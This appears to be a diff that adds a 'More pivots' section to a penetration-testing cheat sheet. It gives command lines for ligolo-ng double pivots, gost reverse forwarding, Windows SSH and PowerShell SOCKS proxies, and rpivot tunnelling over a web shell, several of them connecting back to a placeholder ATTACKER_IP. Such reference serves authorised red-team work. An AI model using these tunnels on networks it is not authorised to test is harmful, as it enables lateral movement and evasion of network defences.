@@ -165,3 +165,35 @@ ssh -L 8080:INTERNAL_WEB:80 -N USER@PIVOT_IP   # then http://127.0.0.1:8080
 - Only HTTP(S) egress, Linux or Windows pivot → **chisel reverse**.
 - Need to nmap/scan a whole subnet naturally → **ligolo-ng**.
 - Windows box, no uploads allowed → **netsh portproxy** / **plink**.
+
+---
+
+## 11. More pivots
+
+### Double pivot with ligolo-ng
+```bash
+# second agent, bound on the first pivot, reached over the first tunnel:
+pivot1$ ./agent -connect ATTACKER_IP:11601 -ignore-cert
+# add a second listener/route per subnet in the ligolo console (ifconfig -> ip route add ...)
+ligolo> listener_add --addr 0.0.0.0:11601 --to 0.0.0.0:11601 --tcp   # relay for pivot2
+```
+
+### gost (flexible, cross-platform)
+```bash
+attacker$ gost -L socks5://:1080                   # local SOCKS
+pivot$    gost -L rtcp://:2222/TARGET:22 -F ATTACKER_IP:PORT   # reverse TCP fwd
+pivot$    gost -L socks5://:1080 -F forward         # chainable
+```
+
+### Windows native SSH & SOCKS (modern builds ship OpenSSH)
+```
+ssh -D 1080 -N USER@ATTACKER_IP           # from the Windows pivot
+# PowerShell Invoke-SocksProxy (in-memory SOCKS on the pivot)
+Import-Module .\Invoke-SocksProxy.ps1; Invoke-SocksProxy -bindPort 1080
+```
+
+### rpivot / pivotnacci (SOCKS over HTTP through a web shell)
+```bash
+attacker$ python server.py --server-port 9999 --proxy-port 1080
+pivot$    python client.py --server-ip ATTACKER_IP --server-port 9999
+```
